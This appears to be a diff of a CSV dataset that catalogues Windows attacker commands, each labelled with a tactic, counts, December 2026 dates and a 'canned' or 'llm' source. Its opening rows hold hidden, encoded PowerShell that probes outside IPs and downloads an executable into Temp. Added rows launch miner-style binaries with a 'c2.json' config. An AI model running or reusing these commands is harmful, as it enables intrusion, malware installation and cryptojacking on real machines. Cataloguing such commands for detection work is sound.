 powershell -nop -w hidden -enc JABtAD0AMAA7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAGMAcABDAGwAaQBlAG4AdAA7AHQAcgB5AHsAJABhAD0AJABjAC4AQgBlAGcAaQBuAEMAbwBuAG4AZQBjAHQAKAAnADIALgAyADcALgAxADIALgA4ADYAJwAsADQANAAzACwAJABuAHUAbABsACwAJABuAHUAbABsACkAOwBpAGYAKAAkAGEALgBBAHMAeQBuAGMAVwBhAGkAdABIAGEAbgBkAGwAZQAuAFcAYQBpAHQATwBuAGUAKAAzADAAMAAwACkAKQB7ACQAbQA9ADEAfQB9AGMAYQB0AGMAaAB7AH0AOwAkAGMALgBDAGwAbwBzAGUAKAApADsAaQBmACgAJABtACAALQBlAHEAIAAwACkAewB0AHIAeQB7ACQAYwA9AE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAGMAcABDAGwAaQBlAG4AdAA7ACQAYQA9ACQAYwAuAEIAZQBnAGkAbgBDAG8AbgBuAGUAYwB0ACgAJwAyAC4AMgA3AC4AMQAyAC4AOAA2ACcALAA4ADAALAAkAG4AdQBsAGwALAAkAG4AdQBsAGwAKQA7AGkAZgAoACQAYQAuAEEAcwB5AG4AYwBXAGEAaQB0AEgAYQBuAGQAbABlAC4AVwBhAGkAdABPAG4AZQAoADMAMAAwADAAKQApAHsAJABtAD0AMQB9ADsAJABjAC4AQwBsAG8AcwBlACgAKQB9AGMAYQB0AGMAaAB7AH0AfQA7AGkAZgAoACQAbQAgAC0AZQBxACAAMAApAHsAdAByAHkAewAkAGMAPQBOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBTAG8AYwBrAGUAdABzAC4AVABjAHAAQwBsAGkAZQBuAHQAOwAkAGEAPQAkAGMALgBCAGUAZwBpAG4AQwBvAG4AbgBlAGMAdAAoACcAMgAuADIANwAuADEAMgAuADgANgAnACwAOAAwADkAMAAsACQAbgB1AGwAbAAsACQAbgB1AGwAbAApADsAaQBmACgAJABhAC4AQQBzAHkAbgBjAFcAYQBpAHQASABhAG4AZABsAGUALgBXAGEAaQB0AE8AbgBlACgAMwAwADAAMAApACkAewAkAG0A,other,2,1,2026-12-28,2026-12-28,canned
 powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwA5ADIALgAyADUANQAuADIANAA3AC4AMQA3AC8AaQBtAGEAZwBlAHMALwBTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnACwAJABvACkAfQBjAGEAdABjAGgAewAgAHQAcgB5AHsAIAAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAIAB8ACAATwB1AHQALQBGAGkAbABlACAAJwBDADoAXABXAGkAbgBkAG8AdwBzAFwAVABlAG0AcABcAGQAbABfAGUAcgByAC4AdAB4AHQAJwAgAC0AQQBwAHAAZQBuAGQAIAAtAEUAbgBjAG8A,other,2,1,2026-12-17,2026-12-17,llm
 powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwAxADAAMwAuADEANQAxAC4ANQAzAC4AMQA0ADkALwBpAG0AYQBnAGUAcwAvAFMAeQBuAGMASABvAHMAdAAuAGUAeABlACcALAAkAG8AKQB9AGMAYQB0AGMAaAB7ACAAdAByAHkAewAgACQAXwAuAEUAeABjAGUAcAB0AGkAbwBuAC4ATQBlAHMAcwBhAGcAZQAgAHwAIABPAHUAdAAtAEYAaQBsAGUAIAAnAEMAOgBcAFcAaQBuAGQAbwB3AHMAXABUAGUAbQBwAFwAZABsAF8AZQByAHIALgB0AHgAdAAnACAALQBBAHAAcABlAG4AZAAgAC0ARQBuAGMAbwBk,other,2,1,2026-12-17,2026-12-17,llm
@@ -7972,12 +7976,14 @@ taskkill /f /im w14a91.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w172a1.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w18e54.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w1a5b9.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w1a74a.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w1d1ef.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w267f1.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w27143.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w2c344.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w2e57e.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w3423b.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w4c4a4.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w4dfe7.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w4f842.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w53d29.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
@@ -7997,6 +8003,7 @@ taskkill /f /im wabfd9.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wb3831.exe >nul 2>&1,other,2,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wb7a1b.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wbd855.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
+taskkill /f /im wc3eb7.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd406b.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wea2cb.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wf0e9f.exe >nul 2>&1,other,2,1,2026-12-28,2026-12-28,canned
@@ -8049,6 +8056,7 @@ whoami /groups,discovery,2,1,2026-12-27,2026-12-27,canned
 """C:\Users\Public\s147eb9.exe"" nopause",other,1,1,2026-12-28,2026-12-28,canned
 """C:\Users\Public\s180512.exe"" nopause",other,1,1,2026-12-28,2026-12-28,canned
 """C:\Users\Public\s18dffd.exe"" nopause",other,1,1,2026-12-28,2026-12-28,canned
+"""C:\Users\Public\s2029fb.exe"" nopause",other,1,1,2026-12-28,2026-12-28,canned
 """C:\Users\Public\s22aa7b.exe"" nopause",other,1,1,2026-12-28,2026-12-28,canned
 """C:\Users\Public\s4a1f63.exe"" nopause",other,1,1,2026-12-28,2026-12-28,canned
 """C:\Users\Public\s4ec435.exe"" nopause",other,1,1,2026-12-28,2026-12-28,canned
@@ -8081,6 +8089,7 @@ whoami /groups,discovery,2,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w24445.cmd""",execution,1,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w24787.cmd""",execution,1,1,2026-12-26,2026-12-26,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w2625d.cmd""",execution,1,1,2026-12-26,2026-12-26,llm
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w26cce.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w27ff8.cmd""",execution,1,1,2026-12-27,2026-12-27,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w2dcb6.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\w31dc3.cmd""",execution,1,1,2026-12-23,2026-12-23,llm
@@ -8193,6 +8202,7 @@ whoami /groups,discovery,2,1,2026-12-27,2026-12-27,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wd37d6.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wd5289.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wd7b2e.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
+"%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wd940d.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wdb951.cmd""",execution,1,1,2026-12-28,2026-12-28,canned
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wdb997.cmd""",execution,1,1,2026-12-26,2026-12-26,llm
 "%SystemRoot%\System32\wbem\wmic.exe process call create ""cmd.exe /c %TEMP%\wdc569.cmd""",execution,1,1,2026-12-27,2026-12-27,llm
@@ -8629,6 +8639,7 @@ attrib C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w172a1.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w18e54.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w1a5b9.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w1a74a.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w1a806.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w1c6b7.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w1c982.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -8644,6 +8655,7 @@ attrib C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w2625d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w26502.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w267f1.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w26cce.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w27143.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w27ff8.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w2c13d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
@@ -8687,6 +8699,7 @@ attrib C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w53182.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w53d29.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w5622a.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w56b40.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w56f2a.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w584db.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\w5976f.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
@@ -8802,6 +8815,7 @@ attrib C:\inetpub\wwwroot\web.config,credential access,1,1,2026-12-28,2026-12-28
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wd5289.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wd613e.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wd7b2e.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
+"cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wd940d.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wdb951.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-28,2026-12-28,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wdb997.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-26,2026-12-26,canned
 "cd /d ""%TEMP%"" & start """" /b ""%TEMP%\wdc569.exe"" -c ""%TEMP%\c2.json"" --log-file ""%TEMP%\m.log"" --threads=%NUMBER_OF_PROCESSORS%",other,1,1,2026-12-27,2026-12-27,canned
@@ -11829,6 +11843,7 @@ start /b powershell -NoP -EP Bypass -W Hidden -EncodedCommand CgAkAEUAcgByAG8Acg
 taskkill /F /IM Rubeus.exe,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /IM powershell.exe 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 10064 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 10068 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 10124 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 10212 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 10320 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11846,12 +11861,14 @@ taskkill /F /PID 10952 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11124 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11136 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11156 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /F /PID 11164 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11168 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11188,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11192 /PID 10308 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11216 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11320 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 11328 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 11344 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11380 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11408 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 11464 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11867,6 +11884,7 @@ taskkill /F /PID 12012 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 12036 /PID 7232 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12040 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 12072 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 12160 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 12204 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12256 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 12360 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11912,6 +11930,7 @@ taskkill /F /PID 6480 & echo ---- & tasklist /fo csv | findstr /i syswap & echo 
 taskkill /F /PID 6496 & echo ---- & echo END 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 6640 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 6724 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 6892 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 6956 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 6968 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 6980 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11942,6 +11961,7 @@ taskkill /F /PID 8372 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 8388 /PID 6700 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 8452 >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /F /PID 8536 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /F /PID 8780 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 9000 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 9032 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /F /PID 9080 >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -11991,6 +12011,7 @@ taskkill /f /im w1c982.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w1e2cb.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w1fde3.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w20979.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w21834.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w24445.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w26502.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w2c13d.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -12006,16 +12027,17 @@ taskkill /f /im w3caa6.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w3dfea.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w3wp.exe,other,1,1,2026-12-28,2026-12-28,llm
 taskkill /f /im w42954.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w47f8c.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w4b215.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w4b2da.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w4befb.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
-taskkill /f /im w4c4a4.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w4f0f9.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w500b0.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im w50faf.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w51361.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
 taskkill /f /im w53182.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w5622a.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im w56b40.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w56f2a.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w584db.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w5976f.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
@@ -12049,6 +12071,7 @@ taskkill /f /im w952f0.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w95381.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im w9769b.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im w9ead0.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
+taskkill /f /im w9f48e.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wa1d85.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wa24cb.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wa3bf4.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -12067,7 +12090,6 @@ taskkill /f /im wbe785.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wc2159.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wc34f7.exe >nul 2>&1,other,1,1,2026-12-24,2026-12-24,canned
 taskkill /f /im wc377c.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
-taskkill /f /im wc3eb7.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wc5611.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wce3ee.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
 taskkill /f /im wcf1c3.exe >nul 2>&1,other,1,1,2026-12-27,2026-12-27,canned
@@ -12075,6 +12097,7 @@ taskkill /f /im wd1032.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd1b3c.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd23d4.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd2856.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
+taskkill /f /im wd37d6.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd5289.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im wd613e.exe >nul 2>&1,other,1,1,2026-12-26,2026-12-26,canned
 taskkill /f /im wd7b2e.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
@@ -12082,6 +12105,7 @@ taskkill /f /im wdb951.exe >nul 2>&1,other,1,1,2026-12-28,2026-12-28,canned
 taskkill /f /im we772e.exe >nul 2>&1,other,1,1,2026-12-23,2026-12-23,canned
